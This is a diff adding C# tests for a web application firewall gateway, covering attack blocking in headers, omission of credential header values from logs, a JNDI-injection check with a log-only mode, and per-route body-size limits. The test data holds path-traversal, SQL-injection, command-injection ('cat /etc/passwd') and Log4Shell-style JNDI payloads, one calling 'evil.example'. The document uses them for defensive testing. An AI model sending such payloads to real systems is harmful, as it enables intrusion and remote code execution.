@@ -110,6 +110,102 @@ public sealed class RequestLogTests
         Assert.Equal(5, (await RowsAsync(gateway)).Count);
     }
 
+    [Fact]
+    public async Task Attacks_in_any_header_are_blocked_and_credential_headers_are_not_quoted()
+    {
+        await using var gateway = new Gateway();
+        await gateway.InitializeAsync();
+        var configuration = (await gateway.Store.GetLastKnownGoodAsync(Ct))!.Configuration;
+        configuration.Rules.Add(new WafRule
+        {
+            Name = "customer-key",
+            Action = RuleAction.LogOnly,
+            Conditions = { new RuleCondition { Field = ConditionField.Header, HeaderName = "X-Customer-Key", Operator = ConditionOperator.Equals, Values = { "k-123" } } },
+        });
+        Assert.True((await gateway.App.Services.GetRequiredService<IGatewayConfigurationService>().ActivateAsync(configuration, AuditActor.System("test"), null, Ct)).Succeeded);
+
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/a", configure: r => r.Headers.Add("X-Api-Version", "../../etc/passwd")));
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/b", configure: r => r.Headers.TryAddWithoutValidation("Authorization", "Bearer auth-secret' OR '1'='1")));
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/c", configure: r => r.Headers.Add("X-Customer-Key", "key-secret; cat /etc/passwd")));
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/d", configure: r => r.Headers.Add("Cookie", "pref=..%2F..%2Fetc%2Fpasswd")));
+
+        await WaitUntilAsync(() => Statistics(gateway).Written >= 4);
+        var rows = await RowsAsync(gateway);
+
+        Assert.StartsWith("PathTraversal in Header 'X-Api-Version': ", rows[0].Detail, StringComparison.Ordinal);
+        Assert.Contains("../../etc", rows[0].Detail, StringComparison.Ordinal); // an ordinary header is quoted
+        Assert.Equal("SqlInjection in Header 'Authorization': (header value not logged)", rows[1].Detail);
+        Assert.EndsWith("in Header 'X-Customer-Key': (header value not logged)", rows[2].Detail, StringComparison.Ordinal);
+        Assert.Equal("PathTraversal in Cookie 'pref': (cookie value not logged)", rows[3].Detail);
+
+        SqliteConnection.ClearAllPools();
+        var bytes = await ReadSharedAsync(Path.Combine(gateway.DataDirectory, "events.db"))
+            + await ReadSharedAsync(Path.Combine(gateway.DataDirectory, "events.db-wal"));
+        Assert.DoesNotContain("auth-secret", bytes, StringComparison.Ordinal);
+        Assert.DoesNotContain("key-secret", bytes, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task A_new_check_blocks_and_in_log_only_mode_is_logged_as_would_block()
+    {
+        await using var gateway = new Gateway();
+        await gateway.InitializeAsync();
+        var jndi = "/?q=" + Uri.EscapeDataString("${${lower:j}ndi:ldap://evil.example/a}");
+
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, jndi)); // a new installation blocks
+
+        var configuration = (await gateway.Store.GetLastKnownGoodAsync(Ct))!.Configuration;
+        configuration.Settings.AttackDetection.JndiInjection = DetectionMode.LogOnly; // as an upgraded installation
+        Assert.True((await gateway.App.Services.GetRequiredService<IGatewayConfigurationService>().ActivateAsync(configuration, AuditActor.System("test"), null, Ct)).Succeeded);
+
+        Assert.Equal(HttpStatusCode.OK, await SendAsync(gateway, jndi));
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/?q=" + Uri.EscapeDataString("' OR '1'='1"))); // other categories still block
+
+        await WaitUntilAsync(() => Statistics(gateway).Written >= 3);
+        var rows = await RowsAsync(gateway);
+        Assert.Equal(("Blocked", "AttackBlocked", "jndi-lookup"), (rows[0].Action, rows[0].Event, rows[0].RuleName));
+        Assert.Equal(("Forwarded", "AttackDetected", "jndi-lookup"), (rows[1].Action, rows[1].Event, rows[1].RuleName));
+        Assert.StartsWith("JndiInjection in Query", rows[1].Detail, StringComparison.Ordinal);
+    }
+
+    [Theory]
+    [InlineData(BodyTooLargeAction.Refuse, HttpStatusCode.RequestEntityTooLarge, "Blocked", "BodyTooLarge")]
+    [InlineData(BodyTooLargeAction.LogOnly, HttpStatusCode.OK, "Forwarded", "BodyTooLargeLogged")]
+    public async Task A_route_handles_a_body_over_its_limit_by_its_own_setting(BodyTooLargeAction action, HttpStatusCode expected, string logAction, string logEvent)
+    {
+        await using var gateway = new Gateway();
+        await gateway.InitializeAsync();
+        var configuration = (await gateway.Store.GetLastKnownGoodAsync(Ct))!.Configuration;
+        configuration.Settings.AttackDetection.InspectBody = false; // the route's own settings must win
+        configuration.Routes.Single(r => r.Name == "website").Inspection = new FASoft.Waf.Core.Routing.RouteInspectionOptions
+        {
+            InspectBody = true,
+            MaxBodyBytes = 64 * 1024,
+            WhenBodyTooLarge = action,
+        };
+        Assert.True((await gateway.App.Services.GetRequiredService<IGatewayConfigurationService>().ActivateAsync(configuration, AuditActor.System("test"), null, Ct)).Succeeded);
+
+        async Task<HttpStatusCode> PostAsync(int size)
+        {
+            using var request = new HttpRequestMessage(HttpMethod.Post, new Uri($"http://127.0.0.1:{gateway.HttpPort}/upload"))
+            {
+                Content = new StringContent(new string('a', size), Encoding.UTF8, "text/plain"),
+            };
+            request.Headers.Host = "www.example.com";
+            using var response = await gateway.Public.SendAsync(request, Ct);
+            return response.StatusCode;
+        }
+
+        Assert.Equal(HttpStatusCode.OK, await PostAsync(64 * 1024));  // at the limit
+        Assert.Equal(expected, await PostAsync(65 * 1024));            // 1 KB over
+
+        await WaitUntilAsync(() => Statistics(gateway).Written >= 2);
+        var rows = await RowsAsync(gateway);
+        Assert.Null(rows[0].Event);
+        Assert.Equal((logAction, logEvent, "body-too-large", (int)expected), (rows[1].Action, rows[1].Event, rows[1].RuleName, rows[1].StatusCode));
+        Assert.Contains("65,536 bytes", rows[1].Detail, StringComparison.Ordinal);
+    }
+
     /// <summary>
     /// A file's raw contents as text, while SQLite (the log writer, the retention job) may have it open for writing;
     /// empty when it does not exist.
